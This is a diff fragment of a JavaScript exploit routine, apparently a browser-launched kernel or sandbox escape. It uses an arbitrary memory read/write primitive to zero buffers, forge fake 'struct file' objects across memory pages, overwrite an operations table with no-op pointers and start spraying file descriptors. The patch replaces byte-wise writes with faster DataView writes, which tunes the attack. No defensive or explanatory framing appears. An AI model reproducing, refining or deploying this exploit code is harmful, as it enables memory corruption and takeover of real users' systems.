@@ -739,7 +739,7 @@ function run(){
                   var cmdDce=0xc0588212n;
                   var PAD=baseAddr+0x1c00n;
                   var A0=baseAddr+0x3ff8n, A1=PAD+0x000n, FLG2=PAD+0x080n, RDY2=PAD+0x088n, DONE1=PAD+0x090n, OLEN=PAD+0x0a0n, FLGW=PAD+0x0c0n, RBUF=PAD+0x100n;
-                  var zR=function(addr,n){ for(var zi=0;zi<n;zi+=8) RW.write64(addr+BigInt(zi),0); };
+                  var zR=function(addr,n){ RW.setWindow(addr); var o0=Number(addr-RW.base); for(var zi=0;zi<n;zi+=8) RW.view.setBigUint64(o0+zi,0n,true); };
                   var busyWait=function(ms){ var t=performance.now()+ms; while(performance.now()<t){} };
                   var makeWorkerRig=async function(rpcObj, wobj, sentLo, sentHi, tag){
                     await rpcObj("ping");
@@ -999,15 +999,15 @@ function run(){
                   for(var soAddr=SAFE_OPS; soAddr<SAFE_OPS+0x200n; soAddr+=0x30n){
                     for(var so6=0;so6<6;so6++) RW.write64(soAddr+BigInt(so6*8), NOOP_UC);
                   }
-                  // safe fake struct file on every idx*0x4000 page (idx 2..12)
                   for(var sfk=2; sfk<=64; sfk++){
                     var sfa=BigInt(sfk)*0x4000n;
-                    RW.write64(sfa+0x08n, SAFE_OPS);
-                    RW.write32(sfa+0x24n, 3);
-                    RW.write32(sfa+0x28n, 1);
+                    RW.setWindow(sfa); var sfO=Number(sfa-RW.base);
+                    RW.view.setBigUint64(sfO+0x08, SAFE_OPS, true);
+                    RW.view.setUint32(sfO+0x24, 3, true);
+                    RW.view.setUint32(sfO+0x28, 1, true);
                   }
                   for(var ff0=0;ff0<6;ff0++) RW.write64(F+BigInt(ff0*8), NOOP_UC);
-                  for(var rb0=0; rb0<2040; rb0++) RW.write8(RBUF+BigInt(rb0),0);
+                  RW.setWindow(RBUF); var rbO=Number(RBUF-RW.base); for(var rb0=0; rb0<2040; rb0+=8) RW.view.setBigUint64(rbO+rb0,0n,true);
                   RW.write8(RBUF+1n,254); RW.write8(RBUF+3n,127);
                   RW.write32(OLEN,2040);
                   var sprayFds=[], sprayCalls=[];
